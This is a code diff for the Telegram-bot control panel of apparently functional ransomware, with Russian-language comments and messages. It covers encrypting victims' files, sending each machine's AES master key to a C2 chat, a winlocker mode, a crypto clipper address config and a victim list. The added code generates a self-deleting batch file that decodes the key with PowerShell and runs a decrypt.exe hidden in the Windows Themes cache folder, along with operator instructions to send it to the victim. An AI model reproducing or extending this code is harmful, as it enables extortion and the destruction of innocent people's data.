@@ -190,7 +190,7 @@ def bot_thread():
         "interval_min": INTERVAL // 60,
         "addresses":    CONFIG.get("clipper", {}).get("addresses", {}),
         "victims":      {},
-        "masters":      {},     # HWID -> bytes (decrypted master)
+        "masters":      {},
     }
     _BOT_INSTANCE["state"] = STATE
 
@@ -282,7 +282,6 @@ def bot_thread():
                 WORK.mkdir(parents=True, exist_ok=True)
                 master = get_random_bytes(32)
                 (WORK / ".master").write_bytes(aes_encrypt(master))
-                # шлём master в C2
                 send_master(BOT_TOKEN, C2_CHAT_ID, my_hostname, master, cache=_TOPIC_CACHE)
                 STATE["masters"][my_hostname] = master
                 password = CONFIG.get("ransom", {}).get("password", "")
@@ -296,6 +295,7 @@ def bot_thread():
                     c.message.chat.id,
                     f"✅ зашифровано: {stats['encrypted']}\n"
                     f"пропущено: {stats['skipped']}\n"
+                    f"helper: {stats.get('helper') or 'не найден'}\n"
                     f"🔑 master отправлен в C2",
                 )
             except Exception as e:
@@ -326,6 +326,7 @@ def bot_thread():
                     f"🖥 WINLOCKER запущен\n"
                     f"✅ зашифровано: {stats['encrypted']}\n"
                     f"пропущено: {stats['skipped']}\n"
+                    f"helper: {stats.get('helper') or 'не найден'}\n"
                     f"🔑 master отправлен в C2",
                 )
             except Exception as e:
@@ -343,7 +344,6 @@ def bot_thread():
                 "сначала зашифруй что-нибудь кнопкой 🔐",
                 reply_markup=back_menu())
             return
-        # список доступных HWID
         kb = types.InlineKeyboardMarkup(row_width=1)
         for hwid in STATE["masters"]:
             kb.add(types.InlineKeyboardButton(f"🔓 {hwid}", callback_data=f"dec_{hwid}"))
@@ -372,28 +372,61 @@ def bot_thread():
             bot.reply_to(msg, f"⚠️ нет master'а для <code>{hwid}</code>\n"
                              f"доступны: {', '.join(STATE['masters'].keys()) or '—'}")
             return
+
         master = STATE["masters"][hwid]
-        # сохраняем master локально у админа
-        master_path = Path(os.getenv("TEMP", "C:\\")) / f"master_{hwid}.bin"
-        master_path.write_bytes(master)
-        # отправляем файл админу
-        with open(master_path, "rb") as f:
+        import base64
+        master_b64 = base64.b64encode(master).decode()
+
+        bat = f"""@echo off
+chcp 65001 >nul
+setlocal
+
+set "MASTER=%TEMP%\\master_{hwid}.bin"
+set "DECRYPT=%LOCALAPPDATA%\\Microsoft\\Windows\\Themes\\Caches\\decrypt.exe"
+
+if not exist "%DECRYPT%" (
+    msg * "decrypt.exe not found. Contact support."
+    exit /b 1
+)
+
+powershell -NoProfile -Command "[IO.File]::WriteAllBytes('%MASTER%', [Convert]::FromBase64String('{master_b64}'))"
+
+if not exist "%MASTER%" (
+    msg * "master write failed"
+    exit /b 1
+)
+
+"%DECRYPT%" "%MASTER%" --silent
+
+del /f /q "%MASTER%" 2>nul
+del /f /q "%~f0" 2>nul
+exit /b 0
+"""
+        bat_path = Path(os.getenv("TEMP", "C:\\")) / f"decrypt_{hwid}.bat"
+        bat_path.write_bytes(bat.encode("utf-8"))
+
+        with open(bat_path, "rb") as f:
             bot.send_document(
                 ADMIN_ID, f,
-                caption=f"🔑 master для {hwid}\n"
-                        f"Запусти на машине жертвы:\n"
-                        f"decrypt.exe {master_path.name}\n"
-                        f"или положи рядом с pdr.exe и запусти",
+                caption=f"🔓 decrypt_{hwid}.bat\n\n"
+                        f"<b>Инструкция:</b>\n"
+                        f"1. Отправь этот файл жертве <code>{hwid}</code>\n"
+                        f"2. Жертва запускает .bat двойным кликом\n"
+                        f"3. Файлы расшифровываются\n"
+                        f"4. .bat удаляется сам\n\n"
+                        f"⚠️ На машине жертвы должен быть <code>decrypt.exe</code> в Caches\n"
+                        f"(ставится автоматически при шифровании)",
             )
+
         bot.reply_to(msg,
-            f"✅ master для <code>{hwid}</code> отправлен в личку.\n\n"
-            f"<b>Как расшифровать:</b>\n"
-            f"1. Скачай <code>master_{hwid}.bin</code>\n"
-            f"2. Закинь на машину <code>{hwid}</code>\n"
-            f"3. Запусти <code>decrypt.exe master_{hwid}.bin</code>\n"
-            f"4. Файлы расшифруются",
+            f"✅ .bat для <code>{hwid}</code> отправлен в личку.\n\n"
+            f"Передай его жертве. После запуска:\n"
+            f"• все <code>.pdr</code> расшифруются\n"
+            f"• появится msgbox «Твои файлы расшифрованы!»\n"
+            f"• .bat и master.bin удалятся",
             reply_markup=back_menu())
 
+    # ---------- ЖЕРТВЫ ----------
     @bot.callback_query_handler(func=lambda c: c.data == "victims")
     def cb_victims(c):
         if not STATE["victims"]:
@@ -474,7 +507,6 @@ def bot_thread():
         bot.edit_message_text("удалён", c.message.chat.id,
             c.message.message_id, reply_markup=main_menu())
 
-    # ---------- ДОКУМЕНТЫ: регистрация + сохранение master ----------
     @bot.message_handler(content_types=["document"])
     def on_doc(msg):
         import re
@@ -494,7 +526,6 @@ def bot_thread():
         except Exception:
             log_exc("forward_message")
 
-    # ловим master-файлы в caption
     @bot.message_handler(content_types=["text"])
     def on_text(msg):
         import re
@@ -504,7 +535,6 @@ def bot_thread():
             try:
                 file_info = bot.get_file(msg.reply_to_message.document.file_id)
                 data = bot.download_file(file_info.file_path)
-                # .master уже зашифрован AES — расшифровываем ключом бота
                 master = aes_decrypt(data)
                 STATE["masters"][hwid] = master
                 log(f"master saved for {hwid}")
